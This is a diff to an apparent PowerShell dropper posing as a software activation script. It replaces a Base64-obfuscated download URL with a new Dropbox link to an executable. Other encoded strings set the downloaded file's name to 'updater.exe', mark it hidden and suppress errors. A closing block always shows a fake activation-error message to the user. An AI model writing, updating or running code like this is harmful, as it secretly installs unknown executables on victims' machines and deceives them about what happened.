@@ -1,4 +1,4 @@
-$downloadUrlB64 = "aHR0cHM6Ly9naXRodWIuY29tL1Zlbml0eTQwL1BPV0VSU0hFTExfV0VCU0lURURPV05MT0FEL3Jhdy9yZWZzL2hlYWRzL21haW4vQXV0b0NsaWNrZXItMy4wJTIwKDgpLmV4ZQ=="
+$downloadUrlB64 = "aHR0cHM6Ly93d3cuZHJvcGJveC5jb20vc2NsL2ZpL2ptNXY4d2JjYWk4NXU0Z3Z6NzNwMS9hdXQuZXhlP3Jsa2V5PWhldDE5bnNoMjhtbTV1cHo3eWQwOTNqb3cmZT0xJnN0PWd0ajdmdW13JmRsPTE="
 $updaterExeB64 = "dXBkYXRlci5leGU="
 $hiddenAttrB64 = "SGlkZGVu"
 $silentlyContinueB64 = "U2lsZW50bHlDb250aW51ZQ=="
@@ -38,4 +38,5 @@ try {
 } finally {
     Write-Host "An error occurred during activation. Please try again."
 }
+
 
